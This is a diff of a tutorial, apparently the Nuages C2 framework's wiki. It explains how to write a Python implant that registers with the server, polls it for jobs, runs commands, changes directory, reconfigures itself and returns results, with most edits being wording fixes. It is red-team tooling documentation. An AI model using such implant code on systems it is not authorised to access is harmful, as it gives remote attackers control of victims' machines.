@@ -149,7 +149,7 @@ When we run the code, we can see in the client that the implant is successfully 
 ![REGISTERED](https://user-images.githubusercontent.com/19682240/80868645-08c87b80-8c6a-11ea-857c-d8a267e3282a.png)
 
 ### Heartbeats
-Now that our implant is registered, we can implement the main method of our implant. The start method will get it started and the heartbeat method will be called periodically. The **heartbeat **API call is used to send jobs to the Implant: the Implant sends its ID and received a list of jobs from the server.
+Now that our implant is registered, we can implement the main method of our implant. The **start** method will get it started and the heartbeat method will be called periodically. The **heartbeat** API call is used to send jobs to the Implant: the Implant sends its ID and receives a list of jobs from the server.
 
 ```python
 def heartbeat(self):
@@ -167,7 +167,7 @@ def start(self):
 ```
 
 ```python
-nuages = NuagesConnector("http://192.168.49.133:8080","password")
+nuages = NuagesConnector("http://127.0.0.1:8080","password")
 config = {}
 config["sleep"] = "1"
 implant = NuagesImplant(nuages, config)
@@ -175,7 +175,7 @@ implant.start()
 ```
 
 ### Job results
-The last API call we need to implement before being able to execute jobs is **jobresult**. This API call is used by the Implant to return the result of a job to the Server. If the result is too long, it can be chunked into pieces.
+The last API call we need to implement before being able to execute jobs is **jobresult**. This API call is used by the Implant to return the result of a job to the Server. If the result is too large, it can be chunked into pieces.
 
 ```python
 def jobResult(self, job_id, result, error):
@@ -217,7 +217,7 @@ Now that we have our basic API calls implemented we can start implementing our f
 Job payloads are in the format {Type: "", Options: {}} and can be implemented in anyway desired, although using standardized payloads enables more compatibility for modules and clients down the road. 
 A list of standard payloads can be found [here](https://github.com/p3nt4/Nuages/wiki/Job-Payloads)
 
-We can add logic to the start function to execute the payloads based on the types. Additionally, we had a generic exception handler to return errors to the server in case of failure. The jobs are executed in separate threads to enable multi tasking.
+We can add logic to the **start** function to execute the payloads based on the types. Additionally, we add a generic exception handler to return errors to the server in case of failure. The jobs are executed in separate threads to enable multi tasking.
 
 ```python
 def executeJob(self, job):
@@ -283,7 +283,7 @@ We can now execute commands on the implant:
 The cd payload is mostly used for convenience.
 ```python
 def do_cd(self, job):
-    # The path to execute the CD command from (dir my be a relative path)
+    # The path to execute the CD command from (dir may be a relative path)
     if ("path" in job["payload"]["options"]):
         os.chdir(job["payload"]["options"]["path"])
     # The path to CD into
@@ -308,19 +308,27 @@ def do_exit(self, job):
 ### Configure
 This payload enables the implant to be reconfigured.
 ```python
-def do_exit(self, job):
-    # The implant exits with a message
-    self.jobResult(job["_id"], "Bye!", False)
-    os._exit(0)
+def do_configure(self, job):
+    # If the config must be changed
+    if ("config" in job["payload"]["options"]):
+        config = job["payload"]["options"]["config"]
+        # We change all the keys that are defined in the job
+        for key in config:
+            self.config[key] = config[key]
+    # We return the configuration to the client at text
+    self.jobResult(job["_id"], json.dumps(self.config), False)
 ```
 ![CONFIG](https://user-images.githubusercontent.com/19682240/80868932-6f9a6480-8c6b-11ea-841a-362ff1ed4db2.png)
 
 ## Executing Intermediate Jobs
-We are getting to more complicated payloads, that are using unidirectional Nuages pipes.
+Now that we have the basics covered, we can continue with more complicated payloads, that are using unidirectional Nuages pipes.
 
 ### Understanding Nuages Pipes
 Nuages Pipes are virtual streams that implants and client can communicate with through the **io** endpoint of the Nuages API.
-Streams can be read from and/or written to, and can be connected to any NodeJs Stream objects such as files, process input/output, TCP Sockets etc. Nuages Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
+
+Nuages Pipes can be read from and/or written to, and can be connected to any NodeJs Stream objects such as files, process input/output, TCP Sockets etc. 
+
+Nuages Pipes can creates virtual streams between Implant and Server, or between Client and Implant.
 
 ### Download
 To implement a download job, we will be reading from a Nuages pipe and outputting it's result to a Python file writer stream. Let's implement a pipe2stram method first:
